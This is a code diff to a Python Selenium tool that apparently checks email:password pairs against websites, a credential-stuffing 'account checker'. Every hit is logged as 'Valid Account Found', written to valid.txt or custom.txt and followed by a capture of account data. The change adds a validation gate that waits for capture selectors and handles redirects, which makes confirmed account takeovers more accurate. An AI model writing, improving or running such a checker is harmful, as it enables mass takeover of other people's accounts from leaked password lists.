@@ -7678,14 +7678,74 @@ def check_account(
             # Split the custom valid link at the '*'
             valid_prefix = custom_valid_link.split("*")[0]
             if browser.current_url.startswith(valid_prefix):
-                print_action(
-                    f"{Fore.GREEN}Valid Account Found (custom): {email}:{password}{Style.RESET_ALL}"
-                )
-                account_valid = True
-                mark_account_checked(email, password, db_name)
-                with open(os.path.join(results_folder, "custom.txt"), "a", encoding='utf-8') as f:
-                    f.write(f"{email}:{password}\n")
-                save_valid_account(email, password, results_folder, browser, capture_settings)
+                # ── Static Link Validation gate for custom valid link ──
+                if var_static_link_validation.get():
+                    # Handle redirect first if redirect_link is specified
+                    redirect_link = capture_settings.get("redirect_link")
+                    if redirect_link:
+                        redirect_prefix = redirect_link.split("*")[0]
+                        if not browser.current_url.startswith(redirect_prefix):
+                            print_action(f"[Static Link Validation] Redirect link specified. Redirecting to {redirect_link} first...")
+                            try:
+                                browser.get(redirect_link)
+                                print_action(f"Redirected to {redirect_link} successfully.")
+                                time.sleep(2)
+                            except Exception as e:
+                                print_action(f"{Fore.RED}Failed to redirect to {redirect_link}: {e}{Style.RESET_ALL}")
+                    
+                    # Run selector validation checks
+                    _slv_passed = False
+                    _capture_sels = {
+                        k: v for k, v in capture_settings.get("css_selectors", {}).items()
+                        if k not in _LOGIN_SELECTOR_KEYS
+                        and v and isinstance(v, str) and v.strip()
+                    }
+                    if _capture_sels:
+                        for _slv_key, _slv_sel in _capture_sels.items():
+                            try:
+                                _slv_el = _safe_find_element(browser, By.CSS_SELECTOR, _slv_sel.strip(), timeout=10, description=f"static-validation target '{_slv_sel}'")
+                                if _slv_el:
+                                    _slv_passed = True
+                                    print_action(
+                                        f"{Fore.GREEN}[Static Link Validation] CSS selector "
+                                        f"'{_slv_key}' ('{_slv_sel}') captured — validity confirmed.{Style.RESET_ALL}"
+                                    )
+                                    break
+                            except Exception:
+                                pass
+                        if not _slv_passed:
+                            print_action(
+                                f"{Fore.RED}[Static Link Validation] URL matched but NO "
+                                f"CSS capture selectors found after waiting — marking account "
+                                f"INVALID.{Style.RESET_ALL}"
+                            )
+                    else:
+                        print_action(
+                            f"{Fore.YELLOW}[Static Link Validation] Toggle is ON but no "
+                            f"capture CSS selectors are defined — falling back to "
+                            f"URL-only validation.{Style.RESET_ALL}"
+                        )
+                        _slv_passed = True
+                    
+                    if _slv_passed:
+                        print_action(
+                            f"{Fore.GREEN}Valid Account Found (custom): {email}:{password}{Style.RESET_ALL}"
+                        )
+                        account_valid = True
+                        mark_account_checked(email, password, db_name)
+                        with open(os.path.join(results_folder, "custom.txt"), "a", encoding='utf-8') as f:
+                            f.write(f"{email}:{password}\n")
+                        save_valid_account(email, password, results_folder, browser, capture_settings)
+                else:
+                    # Toggle OFF -> Original URL-only behavior
+                    print_action(
+                        f"{Fore.GREEN}Valid Account Found (custom): {email}:{password}{Style.RESET_ALL}"
+                    )
+                    account_valid = True
+                    mark_account_checked(email, password, db_name)
+                    with open(os.path.join(results_folder, "custom.txt"), "a", encoding='utf-8') as f:
+                        f.write(f"{email}:{password}\n")
+                    save_valid_account(email, password, results_folder, browser, capture_settings)
 
         # --- 2FA / REDIRECT DETECTION LOGIC ---
         tfa_link = capture_settings.get("2fa_link")
@@ -7703,11 +7763,21 @@ def check_account(
             valid_prefix = valid_link.split("*")[0]
             if browser.current_url.startswith(valid_prefix):
                 # ── Static Link Validation gate ──────────────────────────
-                # When enabled: URL match alone is insufficient. At least
-                # one user-defined CSS capture selector must resolve on the
-                # page to confirm validity (guards against static-URL sites
-                # where target_link == valid_link by design).
                 if var_static_link_validation.get():
+                    # Handle redirect first if redirect_link is specified
+                    redirect_link = capture_settings.get("redirect_link")
+                    if redirect_link:
+                        redirect_prefix = redirect_link.split("*")[0]
+                        if not browser.current_url.startswith(redirect_prefix):
+                            print_action(f"[Static Link Validation] Redirect link specified. Redirecting to {redirect_link} first...")
+                            try:
+                                browser.get(redirect_link)
+                                print_action(f"Redirected to {redirect_link} successfully.")
+                                time.sleep(2)
+                            except Exception as e:
+                                print_action(f"{Fore.RED}Failed to redirect to {redirect_link}: {e}{Style.RESET_ALL}")
+                    
+                    # Run selector validation checks
                     _slv_passed = False
                     _capture_sels = {
                         k: v for k, v in capture_settings.get("css_selectors", {}).items()
@@ -7717,12 +7787,12 @@ def check_account(
                     if _capture_sels:
                         for _slv_key, _slv_sel in _capture_sels.items():
                             try:
-                                _slv_el = browser.find_element(By.CSS_SELECTOR, _slv_sel.strip())
+                                _slv_el = _safe_find_element(browser, By.CSS_SELECTOR, _slv_sel.strip(), timeout=10, description=f"static-validation target '{_slv_sel}'")
                                 if _slv_el:
                                     _slv_passed = True
                                     print_action(
                                         f"{Fore.GREEN}[Static Link Validation] CSS selector "
-                                        f"'{_slv_key}' captured — validity confirmed.{Style.RESET_ALL}"
+                                        f"'{_slv_key}' ('{_slv_sel}') captured — validity confirmed.{Style.RESET_ALL}"
                                     )
                                     break
                             except Exception:
@@ -7730,39 +7800,36 @@ def check_account(
                         if not _slv_passed:
                             print_action(
                                 f"{Fore.RED}[Static Link Validation] URL matched but NO "
-                                f"CSS capture selectors found — marking account "
+                                f"CSS capture selectors found after waiting — marking account "
                                 f"INVALID.{Style.RESET_ALL}"
                             )
                     else:
-                        # No capture selectors defined → cannot enforce the gate
                         print_action(
                             f"{Fore.YELLOW}[Static Link Validation] Toggle is ON but no "
                             f"capture CSS selectors are defined — falling back to "
                             f"URL-only validation.{Style.RESET_ALL}"
                         )
                         _slv_passed = True
-
+                    
                     if _slv_passed:
+                        print_action(
+                            f"{Fore.GREEN}Valid Account Found: {email}:{password}{Style.RESET_ALL}"
+                        )
                         account_valid = True
-                    # else: account_valid stays False
+                        mark_account_checked(email, password, db_name)
+                        with open(os.path.join(results_folder, "valid.txt"), "a", encoding='utf-8') as f:
+                            f.write(f"{email}:{password}\n")
+                        save_valid_account(email, password, results_folder, browser, capture_settings)
                 else:
-                    # Toggle OFF → existing URL-only behavior (zero regression)
-                    account_valid = True
-                # ─────────────────────────────────────────────────────────
-
-                if account_valid:
+                    # Toggle OFF -> Original URL-only behavior (zero regression)
                     print_action(
                         f"{Fore.GREEN}Valid Account Found: {email}:{password}{Style.RESET_ALL}"
                     )
-
+                    account_valid = True
                     mark_account_checked(email, password, db_name)
-
                     with open(os.path.join(results_folder, "valid.txt"), "a", encoding='utf-8') as f:
                         f.write(f"{email}:{password}\n")
-
-                    save_valid_account(
-                        email, password, results_folder, browser, capture_settings
-                    )
+                    save_valid_account(email, password, results_folder, browser, capture_settings)
 
         if account_valid:
             # on_success lifecycle hook
@@ -7786,10 +7853,11 @@ def check_account(
                 f"{Fore.RED}Invalid Account: {email}:{password}{Style.RESET_ALL}"
             )
 
-        # Handle Redirect Link if provided
+        # Handle Redirect Link if provided (skip if static link validation was enabled,
+        # as it already navigated to the redirect page to perform selector checking).
         redirect_link = capture_settings.get("redirect_link")
 
-        if account_valid and redirect_link:
+        if account_valid and redirect_link and not var_static_link_validation.get():
             print_action(f"Redirecting to {redirect_link} after 5 seconds...")
             time.sleep(5)
 
